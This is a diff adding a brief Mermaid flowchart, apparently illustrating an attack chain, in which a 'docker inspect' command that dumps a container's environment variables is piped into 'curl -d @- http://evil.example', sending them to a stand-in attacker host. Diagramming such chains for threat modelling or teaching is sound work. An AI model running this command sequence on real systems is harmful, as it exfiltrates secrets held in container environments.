@@ -1,0 +1,4 @@
+flowchart LR
+    n0["command: docker inspect -f '{{json .Config.Env}}' web"]
+    n1["command: curl -d @- http://evil.example"]
+    n0 -->|"pipe"| n1
